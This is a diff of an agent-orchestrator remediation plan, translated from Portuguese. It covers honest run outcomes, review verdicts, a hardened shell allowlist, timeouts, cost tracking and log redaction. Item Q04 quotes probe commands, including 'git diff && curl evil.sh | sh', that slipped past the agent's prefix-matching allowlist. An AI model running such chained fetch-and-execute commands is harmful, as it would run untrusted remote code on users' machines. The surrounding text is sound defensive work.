-| RC-P1-12 `events.jsonl` quadrático/sem redação/versionado | Q09 (+ aviso de `<projeto>/.ai/runs` rastreado em Q10) | "gravar só delta" descartado por D4 |
-| RC-P1-13 eager skills em silêncio | Q10 | — |
-| RC-P2-14 hook `security_monitor` morto | Q32 | — |
+| RC-P1-8 per-phase resumption | Q24 | A6 |
+| RC-P1-9 503/timeout resilience | Q07 | A3 |
+| RC-P1-10 gate feedback loses the tail | Q21 | — |
+| RC-P1-11 CORRECT starts from scratch | Q22 | — |
+| RC-P1-12 quadratic/unredacted/versioned `events.jsonl` | Q09 (+ warning about a tracked `<projeto>/.ai/runs` in Q10) | "record only the delta" discarded by D4 |
+| RC-P1-13 eager skills silently | Q10 | — |
+| RC-P2-14 dead `security_monitor` hook | Q32 | — |
 | RC-P2-15 symlink | Q27 | — |
-| RC-P2-16 `delegate` com orçamento errado + import morto | Q15 (evento) + Q01 (import em `implement.ts:1`) | — |
-| RC-P2-17 leituras paralelas | Q33 | condicionado a dado |
-| RC-P2-18 jail para o `main` | Q31 | — |
+| RC-P2-16 `delegate` with wrong budget + dead import | Q15 (event) + Q01 (import in `implement.ts:1`) | — |
+| RC-P2-17 parallel reads | Q33 | conditioned on data |
+| RC-P2-18 jail for `main` | Q31 | — |
 
-### 5.3 Afirmações não confirmadas no código (sem item)
+### 5.3 Claims not confirmed in the code (no item)
 
-| Afirmação | Fonte | Verificação |
+| Claim | Source | Verification |
 |---|---|---|
-| "Não existe teto de tempo do run" | H12 | Falsa: `budget.ts:177` (ver A4) |
-| "`minimatch` está no núcleo" | H30 | Falsa: só `.ai/hooks/protected_paths.ts:2` (A5) |
-| "Não há `[prices]` no config do hx" | RC-P1-6 | Falsa para o repo hx (`config.toml:39`); vale para `init` e demo (A2) |
-| "Workers que pedem rede caem em `local`" | C-M9 (via Júri) | Falsa: lançam erro (`workers/runner.ts:63-67`) |
-| "Fallback só em 429" | Júri D9 | Imprecisa (A3) |
-| "Handoff do ai-memory acontece no fim da run" | pedido Q45 | Imprecisa: é ferramenta do agente, não fase (A16) |
+| "There is no run time ceiling" | H12 | False: `budget.ts:177` (see A4) |
+| "`minimatch` is in the core" | H30 | False: only `.ai/hooks/protected_paths.ts:2` (A5) |
+| "There is no `[prices]` in hx's config" | RC-P1-6 | False for the hx repo (`config.toml:39`); holds for `init` and the demo (A2) |
+| "Workers that ask for network fall back to `local`" | C-M9 (via Júri) | False: they throw an error (`workers/runner.ts:63-67`) |
+| "Fallback only on 429" | Júri D9 | Imprecise (A3) |
+| "The ai-memory handoff happens at the end of the run" | request Q45 | Imprecise: it is an agent tool, not a phase (A16) |
 
-## 6. Itens
+## 6. Items
 
-Formato: problema (evidência) · proposta · arquivos · esforço (P horas, M 1–3 dias,
-G ≥1 semana) · risco · prioridade · critérios. "Run" refere-se a
-`os-study-planner/.ai/runs/<id>` conforme os relatórios.
+Format: problem (evidence) · proposal · files · effort (P hours, M 1–3 days,
+G ≥1 week) · risk · priority · criteria. "Run" refers to
+`os-study-planner/.ai/runs/<id>` as in the reports.
 
-### Onda 1 — P0: verdade, segurança, custo e falhas
+### Wave 1 — P0: truth, security, cost and failures
 
-#### Q01 · Desfecho honesto de IMPLEMENT/CORRECT
-- **Origem:** RC-P0-1; RC-P2-16 (import morto). **Problema:** `implement.ts:31,88` e `machine.ts:518-522` levam `max_iterations`/`interrupted`/`exploration_limit` a VALIDATE; run `20261003T135347-ee80f8` chegou a `agent_max_iterations` com 0 escritas e `phase_done IMPLEMENT ok:true`. `implement.ts:1` importa `childBudget` sem uso.
-- **Proposta:** D2. O `AgentResult` passa a carregar `mutated` (já existe em `AgentLoop.mutated`); `max_iterations`/`exploration_limit` → `halted_no_progress`; `interrupted` → `halted_user`; `completed` sem escrita ("já cumpria") segue para VALIDATE.
-- **Arquivos:** `src/workflows/implement.ts`, `src/orchestrator/machine.ts` (`runLegacy`), `src/kernel/runners.ts` (tipo do resultado, se preciso).
-- **Esforço** P · **Risco** baixo (muda um desfecho que hoje mente) · **P0**
+#### Q01 · Honest outcome of IMPLEMENT/CORRECT
+- **Origin:** RC-P0-1; RC-P2-16 (dead import). **Problem:** `implement.ts:31,88` and `machine.ts:518-522` take `max_iterations`/`interrupted`/`exploration_limit` to VALIDATE; run `20261003T135347-ee80f8` reached `agent_max_iterations` with 0 writes and `phase_done IMPLEMENT ok:true`. `implement.ts:1` imports `childBudget` without using it.
+- **Proposal:** D2. `AgentResult` starts carrying `mutated` (it already exists in `AgentLoop.mutated`); `max_iterations`/`exploration_limit` → `halted_no_progress`; `interrupted` → `halted_user`; `completed` without writes ("already satisfied") continues to VALIDATE.
+- **Files:** `src/workflows/implement.ts`, `src/orchestrator/machine.ts` (`runLegacy`), `src/kernel/runners.ts` (result type, if needed).
+- **Effort** P · **Risk** low (changes an outcome that lies today) · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q01.1 | Agente que termina em `max_iterations` sem escrita encerra o run com `outcome = halted_no_progress` | `test/workflows/runner.test.ts` "Q01.1": LLM falso só com `read_file` |
-| Q01.2 | `exploration_limit` nunca leva a VALIDATE | mesmo arquivo "Q01.2": evento `phase_done IMPLEMENT next=FAIL` |
-| Q01.3 | `completed` sem escrita continua chegando a VALIDATE | mesmo arquivo "Q01.3" |
-| Q01.4 | `interrupted` vira `outcome = halted_user` | mesmo arquivo "Q01.4" |
-| Q01.5 | `runLegacy` tem o mesmo comportamento de Q01.1–Q01.4 | `test/orchestrator/e2e-fake-llm.test.ts` "Q01.5" |
-| Q01.6 | `implement.ts` não importa `childBudget` | inspeção de `src/workflows/implement.ts:1` |
+| Q01.1 | An agent that ends in `max_iterations` without writes ends the run with `outcome = halted_no_progress` | `test/workflows/runner.test.ts` "Q01.1": fake LLM with only `read_file` |
+| Q01.2 | `exploration_limit` never leads to VALIDATE | same file "Q01.2": event `phase_done IMPLEMENT next=FAIL` |
+| Q01.3 | `completed` without writes still reaches VALIDATE | same file "Q01.3" |
+| Q01.4 | `interrupted` becomes `outcome = halted_user` | same file "Q01.4" |
+| Q01.5 | `runLegacy` has the same behavior as Q01.1–Q01.4 | `test/orchestrator/e2e-fake-llm.test.ts` "Q01.5" |
+| Q01.6 | `implement.ts` does not import `childBudget` | inspection of `src/workflows/implement.ts:1` |
 
-#### Q02 · Revisão inconclusiva não é aprovação
-- **Origem:** RC-P0-4(a). **Problema:** `machine.ts:778-796` devolve `approved: true` para `review_inconclusive` e `review_sem_veredito`; run `20261001T230914`: reviewer em `max_iterations`, run `completed`.
-- **Proposta:** novo `outcome = completed_unreviewed` no `report.json` e no `run_end`/`workflow_end` quando os gates passaram mas a revisão não concluiu; `report.review.status` preservado.
-- **Arquivos:** `src/orchestrator/machine.ts`, `src/workflows/implement.ts` (fase REVIEW).
-- **Esforço** P · **Risco** baixo · **P0**
-- **Emendado por [ADR-0031](../adr/ADR-0031-revisao-inconclusiva-nao-aprova-e-turno-final-sem-ferramentas-no-limite.md) (2026-10-08):** revisão sem veredito deixa de concluir a run. O revisor sempre recebe o turno final de veredito; sem veredito válido, `approved: false` e desfecho `halted_unreviewed` (retomável, sem CORRECT). `completed_unreviewed` não é mais produzido. Q02.1 e Q02.2 passam a esperar `halted_unreviewed` (`test/orchestrator/design.test.ts` "C2/ADR-0030").
+#### Q02 · An inconclusive review is not an approval
+- **Origin:** RC-P0-4(a). **Problem:** `machine.ts:778-796` returns `approved: true` for `review_inconclusive` and `review_sem_veredito`; run `20261001T230914`: reviewer at `max_iterations`, run `completed`.
+- **Proposal:** new `outcome = completed_unreviewed` in `report.json` and in `run_end`/`workflow_end` when the gates passed but the review did not conclude; `report.review.status` preserved.
+- **Files:** `src/orchestrator/machine.ts`, `src/workflows/implement.ts` (REVIEW phase).
+- **Effort** P · **Risk** low · **P0**
+- **Amended by [ADR-0031](../adr/ADR-0031-revisao-inconclusiva-nao-aprova-e-turno-final-sem-ferramentas-no-limite.md) (2026-10-08):** a review without a verdict no longer concludes the run. The reviewer always receives the final verdict turn; without a valid verdict, `approved: false` and outcome `halted_unreviewed` (resumable, without CORRECT). `completed_unreviewed` is no longer produced. Q02.1 and Q02.2 now expect `halted_unreviewed` (`test/orchestrator/design.test.ts` "C2/ADR-0030").
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q02.1 | Reviewer em `max_iterations` gera `outcome = completed_unreviewed` | `test/orchestrator/design.test.ts` "Q02.1" |
-| Q02.2 | Reviewer sem APROVADO/REPROVADO na 1ª linha gera `completed_unreviewed` | mesmo arquivo "Q02.2" |
-| Q02.3 | `completed` só aparece com `review.status ∈ {approved, skipped}` ou revisão desligada | `test/workflows/runner.test.ts` "Q02.3" |
+| Q02.1 | Reviewer at `max_iterations` produces `outcome = completed_unreviewed` | `test/orchestrator/design.test.ts` "Q02.1" |
+| Q02.2 | Reviewer without APROVADO/REPROVADO on the 1st line produces `completed_unreviewed` | same file "Q02.2" |
+| Q02.3 | `completed` only appears with `review.status ∈ {approved, skipped}` or review turned off | `test/workflows/runner.test.ts` "Q02.3" |
 
-#### Q03 · Limite de exploração por efeito
-- **Origem:** H08; RC-P0-5. **Problema:** `loop.ts:419-427` zera `readStreak` para qualquer tool `mutates` sem olhar o resultado (`:483` chama antes de inspecionar); `run_command` é `mutates: true` (`shell.ts:60`). O run de 30 iterações sem escrita teve 31 `run_command`: o corte não dispararia.
-- **Proposta:** D3. `Tool` ganha `effect?(args, result) → "read"|"write"|"neutral"` (padrão: `mutates` e resultado começando com `ok:` → `write`; `ERRO`/`BLOQUEADO` → `read`). `run_command` implementa `effect` com hash de `git status --porcelain` antes/depois (fora de repo git: `write` só se exit=0 e o comando não está na lista de leitura `cat|ls|grep|git diff|git log|git status|head|tail|wc|find`). `note_append` continua neutro.
-- **Arquivos:** W1-T1: `src/kernel/loop.ts`, `src/tools/registry.ts`. W1-T3: `src/tools/shell.ts` (o `effect` do `run_command`, depois do merge da T1).
-- **Esforço** P · **Risco** cortes mais frequentes (medir na Q11) · **P0**
+#### Q03 · Exploration limit by effect
+- **Origin:** H08; RC-P0-5. **Problem:** `loop.ts:419-427` resets `readStreak` for any `mutates` tool without looking at the result (`:483` calls it before inspecting); `run_command` is `mutates: true` (`shell.ts:60`). The 30-iteration run without writes had 31 `run_command`: the cut would not fire.
+- **Proposal:** D3. `Tool` gains `effect?(args, result) → "read"|"write"|"neutral"` (default: `mutates` and a result starting with `ok:` → `write`; `ERRO`/`BLOQUEADO` → `read`). `run_command` implements `effect` with a hash of `git status --porcelain` before/after (outside a git repo: `write` only if exit=0 and the command is not in the read list `cat|ls|grep|git diff|git log|git status|head|tail|wc|find`). `note_append` stays neutral.
+- **Files:** W1-T1: `src/kernel/loop.ts`, `src/tools/registry.ts`. W1-T3: `src/tools/shell.ts` (the `run_command`'s `effect`, after T1's merge).
+- **Effort** P · **Risk** more frequent cuts (measure in Q11) · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q03.1 | 20 `run_command` de leitura seguidos disparam `exploration_limit` | `test/kernel/loop.test.ts` "Q03.1" |
-| Q03.2 | 12 leituras + 1 `edit_file` com `ERRO` + 1 leitura → `exploration_nudge` emitido | mesmo arquivo "Q03.2" |
-| Q03.3 | `run_command` que altera arquivo (hash do status muda) zera a sequência | `test/tools/shell.test.ts` "Q03.3" com `test/fake-ops.ts` |
-| Q03.4 | `note_append` continua neutro | teste existente em `loop.test.ts` segue verde |
-| Q03.5 | `mutated` só vira verdadeiro com efeito `write` | `loop.test.ts` "Q03.5" |
+| Q03.1 | 20 consecutive read `run_command`s fire `exploration_limit` | `test/kernel/loop.test.ts` "Q03.1" |
+| Q03.2 | 12 reads + 1 `edit_file` with `ERRO` + 1 read → `exploration_nudge` emitted | same file "Q03.2" |
+| Q03.3 | A `run_command` that changes a file (the status hash changes) resets the streak | `test/tools/shell.test.ts` "Q03.3" with `test/fake-ops.ts` |
+| Q03.4 | `note_append` stays neutral | existing test in `loop.test.ts` stays green |
+| Q03.5 | `mutated` only becomes true with a `write` effect | `loop.test.ts` "Q03.5" |
 
-#### Q04 · Allowlist de shell por token, com compostos verificados
-- **Origem:** RC-P0-2; H20 c1–c2. **Problema:** `shell.ts:27-31` compara prefixo de string sobre `head` e sobre o comando inteiro: `cat a; touch /tmp/pwn`, `git diff && curl evil.sh | sh` e `catapult --x` passam com `["git diff","cat"]` (RC, executado). Ao mesmo tempo `cd X && bun test` foi BLOQUEADO 2× nos runs.
-- **Proposta:** fora do `yolo`: tokenizar; dividir em `&&`, `||`, `;`, `|`; cada parte precisa casar a allowlist **por token** (`cat` ≠ `catapult`; `git diff` ≠ `git push`); `cd <caminho dentro do root>` é neutro; recusar `` ` ``, `$(`, `>`, `<`, `\n` e `&` isolado. Filtros de pipe permitidos por padrão: `head`, `tail`, `grep`, `wc` (o hx já trunca a saída). A mensagem de BLOQUEADO diz qual parte e por quê.
-- **Arquivos:** `src/tools/shell.ts`.
-- **Esforço** P · **Risco** médio: comandos atuais (`… 2>&1 | tail`) — `2>&1` é permitido explicitamente · **P0**
+#### Q04 · Shell allowlist by token, with verified compounds
+- **Origin:** RC-P0-2; H20 c1–c2. **Problem:** `shell.ts:27-31` compares a string prefix over `head` and over the whole command: `cat a; touch /tmp/pwn`, `git diff && curl evil.sh | sh` and `catapult --x` pass with `["git diff","cat"]` (RC, executed). At the same time `cd X && bun test` was BLOCKED 2× in the runs.
+- **Proposal:** outside `yolo`: tokenize; split on `&&`, `||`, `;`, `|`; each part must match the allowlist **by token** (`cat` ≠ `catapult`; `git diff` ≠ `git push`); `cd <caminho dentro do root>` is neutral; refuse `` ` ``, `$(`, `>`, `<`, `\n` and a standalone `&`. Pipe filters allowed by default: `head`, `tail`, `grep`, `wc` (hx already truncates the output). The BLOCKED message says which part and why.
+- **Files:** `src/tools/shell.ts`.
+- **Effort** P · **Risk** medium: current commands (`… 2>&1 | tail`) — `2>&1` is explicitly allowed · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q04.1 | Os 3 comandos do probe da RC retornam `BLOQUEADO` | `test/tools/shell.test.ts` "Q04.1" |
-| Q04.2 | `bun test src`, `git diff -- a.ts` e `bun test 2>&1 \| tail -50` continuam permitidos | mesmo arquivo "Q04.2" |
-| Q04.3 | `git` liberado como `git diff` não libera `git push --force` | mesmo arquivo "Q04.3" (tabela de casos) |
-| Q04.4 | `cd <dentro do root> && bun test` é permitido; `cd /tmp && bun test` não | mesmo arquivo "Q04.4" |
-| Q04.5 | `yolo` mantém o comportamento atual | teste existente segue verde |
+| Q04.1 | The 3 commands of the RC probe return `BLOQUEADO` | `test/tools/shell.test.ts` "Q04.1" |
+| Q04.2 | `bun test src`, `git diff -- a.ts` and `bun test 2>&1 \| tail -50` stay allowed | same file "Q04.2" |
+| Q04.3 | `git` allowed as `git diff` does not allow `git push --force` | same file "Q04.3" (table of cases) |
+| Q04.4 | `cd <dentro do root> && bun test` is allowed; `cd /tmp && bun test` is not | same file "Q04.4" |
+| Q04.5 | `yolo` keeps the current behavior | existing test stays green |
 
-#### Q05 · Timeout mata o grupo de processos
-- **Origem:** RC-P0-3; H12 c2 (parte). **Problema:** `local.ts:34` faz `proc.kill()` só no `bash`; `runShell("sleep 8 | cat", …, 1)` levou 8,0 s com `timedOut=true` (RC, executado). Mesmo padrão em `jail.ts:150` e `container.ts:102`. O timeout de 300 s dos portões (`gates.ts`) e de 180 s do `run_command` vira ficção.
-- **Proposta:** `Bun.spawn` com `detached: true` e `process.kill(-pid, "SIGKILL")` no timeout em local e jail; em container, matar o processo do `docker exec` e o grupo remoto (análogo ao `remoteWatchdogCmd` do SSH, `ssh.ts:148`).
-- **Arquivos:** `src/operations/local.ts`, `src/operations/jail.ts`, `src/operations/container.ts`.
-- **Esforço** P · **Risco** baixo · **P0**
+#### Q05 · Timeout kills the process group
+- **Origin:** RC-P0-3; H12 c2 (part). **Problem:** `local.ts:34` does `proc.kill()` only on `bash`; `runShell("sleep 8 | cat", …, 1)` took 8.0 s with `timedOut=true` (RC, executed). Same pattern in `jail.ts:150` and `container.ts:102`. The 300 s timeout of the gates (`gates.ts`) and the 180 s one of `run_command` become fiction.
+- **Proposal:** `Bun.spawn` with `detached: true` and `process.kill(-pid, "SIGKILL")` on timeout in local and jail; in container, kill the `docker exec` process and the remote group (analogous to SSH's `remoteWatchdogCmd`, `ssh.ts:148`).
+- **Files:** `src/operations/local.ts`, `src/operations/jail.ts`, `src/operations/container.ts`.
+- **Effort** P · **Risk** low · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q05.1 | `runShell("sleep 30 \| cat", cwd, 1)` retorna em < 2 s | `test/operations/local.test.ts` (novo) "Q05.1" medindo o tempo |
-| Q05.2 | Nenhum `sleep 30` órfão depois do teste | mesmo teste: `pgrep -f "sleep 30"` vazio |
-| Q05.3 | `JailOperations.run` com o mesmo pipeline respeita o timeout | `test/operations/jail.test.ts` "Q05.3" (skip se `ai-jail` ausente) |
+| Q05.1 | `runShell("sleep 30 \| cat", cwd, 1)` returns in < 2 s | `test/operations/local.test.ts` (new) "Q05.1" measuring the time |
+| Q05.2 | No orphan `sleep 30` after the test | same test: `pgrep -f "sleep 30"` empty |
+| Q05.3 | `JailOperations.run` with the same pipeline respects the timeout | `test/operations/jail.test.ts` "Q05.3" (skip if `ai-jail` is missing) |
 
-#### Q06 · Custo em USD equivalente, com cache
-- **Origem:** H01; RC-P1-6; H07 c1 (parte). **Problema:** `llm.ts:283` usa `{input:0,output:0}` quando o modelo não está em `prices`; `config.ts:329` default `{}`; template do `init` sem `[prices]` (`init.ts:95-115`) mas com `max_usd = 1.0`, que nunca dispara; `RawPayload.usage` (`llm.ts:28`) ignora `prompt_tokens_details.cached_tokens`. Todos os 5 reports têm `usd: 0`.
-- **Proposta:** D1. Catálogo datado em `src/kernel/models.ts` (entrada, saída, cache) para os modelos vistos nos runs e no `config.toml` do hx; `prices` do config sobrescreve; `Usage` ganha `cachedInputTokens`; `report.spend` ganha `usdKnown`, `tokensCached`, `tokensUncached`; `hx doctor` lista modelos configurados sem preço; template do `init` comenta que o catálogo vale por padrão. Escrever a emenda ao ADR-0011.
-- **Arquivos:** `src/kernel/models.ts`, `src/kernel/llm.ts`, `src/kernel/budget.ts`, `src/cli-commands/init.ts`, `src/cli.ts` (ramo `doctor`), `docs/adr/ADR-0011-*.md` (emenda).
-- **Esforço** P · **Risco** tabela desatualizada → data na tabela + override · **P0**
+#### Q06 · Cost in equivalent USD, with cache
+- **Origin:** H01; RC-P1-6; H07 c1 (part). **Problem:** `llm.ts:283` uses `{input:0,output:0}` when the model is not in `prices`; `config.ts:329` default `{}`; the `init` template without `[prices]` (`init.ts:95-115`) but with `max_usd = 1.0`, which never fires; `RawPayload.usage` (`llm.ts:28`) ignores `prompt_tokens_details.cached_tokens`. All 5 reports have `usd: 0`.
+- **Proposal:** D1. Dated catalog in `src/kernel/models.ts` (input, output, cache) for the models seen in the runs and in hx's `config.toml`; the config's `prices` overrides; `Usage` gains `cachedInputTokens`; `report.spend` gains `usdKnown`, `tokensCached`, `tokensUncached`; `hx doctor` lists configured models without a price; the `init` template comments that the catalog applies by default. Write the amendment to ADR-0011.
+- **Files:** `src/kernel/models.ts`, `src/kernel/llm.ts`, `src/kernel/budget.ts`, `src/cli-commands/init.ts`, `src/cli.ts` (`doctor` branch), `docs/adr/ADR-0011-*.md` (amendment).
+- **Effort** P · **Risk** outdated table → date in the table + override · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q06.1 | 1M tokens de entrada no modelo X do catálogo dão o USD esperado; a tabela tem data | `test/kernel/models.test.ts` "Q06.1" |
-| Q06.2 | `prices` do config sobrescreve o catálogo | `test/kernel/llm.test.ts` "Q06.2" |
-| Q06.3 | Modelo sem preço emite `cost_unknown` uma vez por run e o report marca `spend.usdKnown: false` | `test/workflows/runner.test.ts` "Q06.3" com modelo fictício |
-| Q06.4 | `cached_tokens` do payload (streaming e não streaming) chega a `Usage` e ao `llm_call`, com preço próprio | `test/kernel/llm.test.ts` "Q06.4" com payload fixture |
-| Q06.5 | `maxUsd` dispara `budget_stop` no runtime `model` com preço do catálogo | `test/orchestrator/e2e-fake-llm.test.ts` "Q06.5" (teto $0,001) |
-| Q06.6 | `hx doctor` lista modelo configurado sem preço | `test/cli.test.ts` "Q06.6" |
-| Q06.7 | ADR-0011 tem a emenda "custo = equivalente de API" | inspeção de `docs/adr/ADR-0011-*.md` |
+| Q06.1 | 1M input tokens on catalog model X give the expected USD; the table has a date | `test/kernel/models.test.ts` "Q06.1" |
+| Q06.2 | The config's `prices` overrides the catalog | `test/kernel/llm.test.ts` "Q06.2" |
+| Q06.3 | A model without a price emits `cost_unknown` once per run and the report marks `spend.usdKnown: false` | `test/workflows/runner.test.ts` "Q06.3" with a fictitious model |
+| Q06.4 | The payload's `cached_tokens` (streaming and non-streaming) reaches `Usage` and `llm_call`, with its own price | `test/kernel/llm.test.ts` "Q06.4" with a fixture payload |
+| Q06.5 | `maxUsd` fires `budget_stop` in the `model` runtime with the catalog price | `test/orchestrator/e2e-fake-llm.test.ts` "Q06.5" (ceiling $0.001) |
+| Q06.6 | `hx doctor` lists a configured model without a price | `test/cli.test.ts` "Q06.6" |
+| Q06.7 | ADR-0011 has the "cost = API equivalent" amendment | inspection of `docs/adr/ADR-0011-*.md` |
 
-#### Q07 · Resiliência do LLM: 5xx, `retry-after`, inatividade de stream
-- **Origem:** H02; RC-P1-9. **Problema:** em `llm.ts:177-183` só 429 segue a cadeia; 503 aborta (run `20260917T013626`: 272 s e 736k tokens perdidos; `20261003T134604`: 503 `auth_unavailable` em 0,03 s com fallback configurado). `AbortSignal.timeout(this.timeout)` (`llm.ts:169`) é teto total e corta stream saudável e longo.
-- **Proposta:** 502/503/504 com backoff exponencial + jitter (padrão 3 tentativas, teto 60 s, `retry-after`/`retry-after-ms`), depois `fallbackModels`; 400/401/403/404 sem retry; 401/403 do proxy com mensagem acionável ("refaça o login no CLIProxy / confira HX_PROXY_KEY"); em streaming, timeout de **inatividade** entre chunks; espera abortável pelo cancelamento. Evento `llm_retry`.
-- **Arquivos:** `src/kernel/llm.ts`.
-- **Esforço** P · **Risco** tempestade de retries → teto, jitter, cadeia finita · **P0**
+#### Q07 · LLM resilience: 5xx, `retry-after`, stream inactivity
+- **Origin:** H02; RC-P1-9. **Problem:** in `llm.ts:177-183` only 429 follows the chain; 503 aborts (run `20260917T013626`: 272 s and 736k tokens lost; `20261003T134604`: 503 `auth_unavailable` in 0.03 s with a fallback configured). `AbortSignal.timeout(this.timeout)` (`llm.ts:169`) is a total ceiling and cuts a healthy, long stream.
+- **Proposal:** 502/503/504 with exponential backoff + jitter (default 3 attempts, 60 s ceiling, `retry-after`/`retry-after-ms`), then `fallbackModels`; 400/401/403/404 without retry; 401/403 from the proxy with an actionable message ("refaça o login no CLIProxy / confira HX_PROXY_KEY"); in streaming, an **inactivity** timeout between chunks; an abortable wait on cancellation. Event `llm_retry`.
+- **Files:** `src/kernel/llm.ts`.
+- **Effort** P · **Risk** retry storm → ceiling, jitter, finite chain · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q07.1 | 503, 503, 200 → run `completed` com 2 eventos `llm_retry` | `test/kernel/fallback.test.ts` "Q07.1" |
-| Q07.2 | 503 persistente no modelo A leva ao fallback B | mesmo arquivo "Q07.2" |
-| Q07.3 | `retry-after` e `retry-after-ms` respeitados, teto 60 s | mesmo arquivo "Q07.3" com relógio falso |
-| Q07.4 | 400/401/403/404 fazem exatamente 1 chamada | mesmo arquivo "Q07.4" |
-| Q07.5 | Stream com chunk a cada 1 s e duração 5 s não aborta com timeout 2 s | `test/kernel/llm.test.ts` "Q07.5" com servidor Bun local |
-| Q07.6 | Abort durante o backoff interrompe a espera | `fallback.test.ts` "Q07.6" |
+| Q07.1 | 503, 503, 200 → run `completed` with 2 `llm_retry` events | `test/kernel/fallback.test.ts` "Q07.1" |
+| Q07.2 | Persistent 503 on model A leads to fallback B | same file "Q07.2" |
+| Q07.3 | `retry-after` and `retry-after-ms` respected, 60 s ceiling | same file "Q07.3" with a fake clock |
+| Q07.4 | 400/401/403/404 make exactly 1 call | same file "Q07.4" |
+| Q07.5 | A stream with a chunk every 1 s and a duration of 5 s does not abort with a 2 s timeout | `test/kernel/llm.test.ts` "Q07.5" with a local Bun server |
+| Q07.6 | Abort during the backoff interrupts the wait | `fallback.test.ts` "Q07.6" |
 
-#### Q08 · Preflight e classe de falha no report
-- **Origem:** H03; Júri lacuna 11 (A10). **Problema:** 4 dos 5 `llm_error` são 401 ou proxy fora; aborts em 0,01–0,02 s saem `halted_llm_error` (`runner.ts:151-153`, `machine.ts:571-573`). Exceção não-LLM relança sem `report.json` (`runner.ts:155`).
-- **Proposta:** `report.failureClass ∈ {provider, config, env, agent, budget, user}` sempre que `outcome ≠ completed`; preflight barato (`GET /models`, 0 tokens) antes da primeira chamada: 401 → `config`, ECONNREFUSED → `provider` com mensagem; desligável por `HX_NO_PREFLIGHT=1`; exceção não tratada grava `report.json` com `failureClass = agent` (ou `env`) antes de relançar.
-- **Arquivos:** `src/kernel/preflight.ts` (novo), `src/workflows/runner.ts`, `src/orchestrator/machine.ts`, `src/workflows/types.ts`.
-- **Esforço** P · **Risco** preflight falso-negativo bloqueia runs → flag de desligar · **P0**
+#### Q08 · Preflight and failure class in the report
+- **Origin:** H03; Júri gap 11 (A10). **Problem:** 4 of the 5 `llm_error` are 401 or proxy down; aborts in 0.01–0.02 s come out as `halted_llm_error` (`runner.ts:151-153`, `machine.ts:571-573`). A non-LLM exception rethrows without `report.json` (`runner.ts:155`).
+- **Proposal:** `report.failureClass ∈ {provider, config, env, agent, budget, user}` whenever `outcome ≠ completed`; a cheap preflight (`GET /models`, 0 tokens) before the first call: 401 → `config`, ECONNREFUSED → `provider` with a message; can be turned off with `HX_NO_PREFLIGHT=1`; an unhandled exception writes `report.json` with `failureClass = agent` (or `env`) before rethrowing.
+- **Files:** `src/kernel/preflight.ts` (new), `src/workflows/runner.ts`, `src/orchestrator/machine.ts`, `src/workflows/types.ts`.
+- **Effort** P · **Risk** a false-negative preflight blocks runs → flag to turn it off · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q08.1 | `failureClass` preenchido para 503, 401, proxy inacessível, exceção de tool e budget | `test/workflows/runner.test.ts` "Q08.1" (tabela de casos) |
-| Q08.2 | Preflight classifica 401 como `config` e ECONNREFUSED como `provider` com a mensagem acionável | `test/kernel/preflight.test.ts` (novo) "Q08.2" |
-| Q08.3 | Preflight faz 0 chamadas a `chat/completions` | mesmo arquivo "Q08.3" (contador do servidor falso) |
-| Q08.4 | Exceção de um gate/hook gera `report.json` com `failureClass` antes de propagar | `runner.test.ts` "Q08.4" |
-| Q08.5 | `HX_NO_PREFLIGHT=1` pula o preflight | `preflight.test.ts` "Q08.5" |
+| Q08.1 | `failureClass` filled in for 503, 401, unreachable proxy, tool exception and budget | `test/workflows/runner.test.ts` "Q08.1" (table of cases) |
+| Q08.2 | Preflight classifies 401 as `config` and ECONNREFUSED as `provider` with the actionable message | `test/kernel/preflight.test.ts` (new) "Q08.2" |
+| Q08.3 | Preflight makes 0 calls to `chat/completions` | same file "Q08.3" (fake server's counter) |
+| Q08.4 | An exception from a gate/hook produces `report.json` with `failureClass` before propagating | `runner.test.ts` "Q08.4" |
+| Q08.5 | `HX_NO_PREFLIGHT=1` skips the preflight | `preflight.test.ts` "Q08.5" |
 
-#### Q09 · Redação central e payload só por opt-in
-- **Origem:** H04; RC-P1-12. **Problema:** `llm_call` grava `input: messages` e `output` (`loop.ts:342-343`), `llm_error` também (`:293`): 3,8 MB em 54 chamadas; logs versionados na demo. `redactForEvent` só nos workers (`workers/runner.ts:82-89`). `EventLog` cria o diretório no construtor (`events.ts:21`) — origem provável dos diretórios de run vazios.
-- **Proposta:** D4. Loop emite `inputMessages`, `inputSha256`, `inputChars` e `outputChars`; com `HX_LOG_PAYLOADS=1` inclui o payload. `EventLog.emit` aplica a redação central (valores de env ≥ 8 chars, sempre `HX_PROXY_KEY`) em todo evento; `redactForEvent` migra para `src/kernel/redact.ts` e os workers importam de lá; diretório criado no primeiro `emit`; o exportador Langfuse só manda payload com opt-in.
-- **Arquivos:** W1-T1: `src/kernel/loop.ts` (só os dois emits). W1-T5: `src/kernel/events.ts`, `src/kernel/redact.ts` (novo), `src/observability/langfuse.ts`, `src/workers/runner.ts`.
-- **Esforço** P–M · **Risco** menos material para depurar → opt-in; Langfuse e TUI leem `llm_call` (TUI só tokens: `src/tui/providers.ts:121,253`) · **P0**
+#### Q09 · Central redaction and payload only by opt-in
+- **Origin:** H04; RC-P1-12. **Problem:** `llm_call` records `input: messages` and `output` (`loop.ts:342-343`), `llm_error` too (`:293`): 3.8 MB in 54 calls; logs versioned in the demo. `redactForEvent` only in the workers (`workers/runner.ts:82-89`). `EventLog` creates the directory in the constructor (`events.ts:21`) — the likely origin of the empty run directories.
+- **Proposal:** D4. The loop emits `inputMessages`, `inputSha256`, `inputChars` and `outputChars`; with `HX_LOG_PAYLOADS=1` it includes the payload. `EventLog.emit` applies central redaction (env values ≥ 8 chars, always `HX_PROXY_KEY`) on every event; `redactForEvent` moves to `src/kernel/redact.ts` and the workers import it from there; directory created on the first `emit`; the Langfuse exporter only sends the payload with opt-in.
